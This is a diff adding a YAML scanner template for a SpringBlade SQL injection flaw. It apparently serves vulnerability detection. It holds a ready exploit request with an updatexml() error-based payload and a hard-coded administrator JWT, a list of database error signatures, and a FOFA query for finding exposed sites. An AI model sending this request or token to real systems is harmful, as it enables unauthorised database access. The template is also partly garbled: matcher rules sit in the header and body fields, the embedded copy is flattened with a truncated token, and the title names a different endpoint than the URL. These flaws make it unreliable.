@@ -1,0 +1,104 @@
+Id:
+VulnIde: 'vuln-Tss-0598-2'
+Name: 'SpringBlade menu/list SQL 注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/blade-system/dict-biz/list?updatexml(1,concat(0x7e,md5(20240729),0x7e),1)=1'
+    Headers: |-
+      Blade-Auth: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzUxMiJ9.eyJpc3MiOiJpc3N1c2VyIiwiYXVkIjoiYXVkaWVuY2UiLCJ0ZW5hbnRfaWQiOiIwMDAwMDAiLCJyb2xlX25hbWUiOiJhZG1pbmlzdHJhdG9yIiwidXNlcl9pZCI6IjExMjM1OTg4MjE3Mzg2NzUyMDEiLCJyb2xlX2lkIjoiMTEyMzU5ODgxNjczODY3NTIwMSIsInVzZXJfbmFtZSI6ImFkbWluIiwib2F1dGhfaWQiOiIiLCJ0b2tlbl90eXBlIjoiYWNjZXNzX3Rva2VuIiwiZGVwdF9pZCI6IjExMjM1OTg4MTM3Mzg2NzUyMDEiLCJhY2NvdW50IjoiYWRtaW4iLCJjbGllbnRfaWQiOiJzd29yZCIsImV4cCI6MTc5MTU3MzkyMiwibmJmIjoxNjkxNTcwMzIyfQ.wxB9etQp2DUL5d3-VkChwDCV3Kp-qxjvhIF_aD_beF_KLwUHV7ROuQeroayRCPWgOcmjsOVq6FWdvvyhlz9j7A
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - "status_code == 500 && contains_all(body, '897a79e10d59a8f1f07247b640f1f8d')"
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】0x01 漏洞描述
+
+  SpringBlade 后台框架 menu/list 存在SQL注入漏洞，攻击者除了可以利用 SQL 注入漏洞获取数据库中的信息（例如，管理员后台密码、站点的用户个人信息）之外，甚至在高权限的情况可向服务器中写入木马，进一步获取服务器系统权限。
+
+
+
+  0x02 漏洞环境
+
+  FOFA语法：body="https://bladex.vip"
+
+
+
+
+
+  0x03 漏洞复现
+
+  构造payload发送请求
+
+
+
+
+
+  0x04 漏洞修复建议
+
+  建议联系厂商进行处理 
+
+  0x05 工具
+
+
+  id: SpringBlade-list-sqli
+
+  info:
+  name: SpringBlade menu/list SQL 注入漏洞
+  author: pitaya
+  severity: high
+
+  http:
+  - raw:
+  - |
+  GET /api/blade-system/dict-biz/list?updatexml(1,concat(0x7e,md5(20240729),0x7e),1)=1 HTTP/1.1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/70.0.3538.77 Safari/537.36
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+  Host: {{Hostname}}
+  Blade-Auth: eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzUxMiJ9.eyJpc3MiOiJpc3N1c2VyIiwiYXVkIjoiYXVkaWVuY2UiLCJ0ZW5hbnRfaWQiOiIwMDAwMDAiLCJyb2xlX25hbWUiOiJhZG1pbmlzdHJhdG9yIiwidXNlcl9pZCI6IjExMjM1OTg4MjE3Mzg2NzUyMDEiLCJyb2xlX2lkIjoiMTEyMzU5ODgxNjczODY3NTIwMSIsInVzZXJfbmFtZSI6ImFkbWluIiwib2F1dGhfaWQiOiIiLCJ0b2tlbl90eXBlIjoiYWNjZXNzX3Rva2VuIiwiZGVwdF9pZCI6IjExMjM1OTg4MTM3Mzg2NzUyMDEiLCJhY2NvdW50IjoiYWRtaW4iLCJjbGllbnRfaWQiOiJzd29yZCIsImV4cCI6MTc5MTU3MzkyMiwibmJmIjoxNjkxNTcwMzIyfQ.wxB9etQp2DUL5d3-VkChwDCV3Kp-qxjvhIF_aD_beF_
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-14625）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://bladex.vip'
+PocType: yaml
+PocNum: 1
+Hash: ""
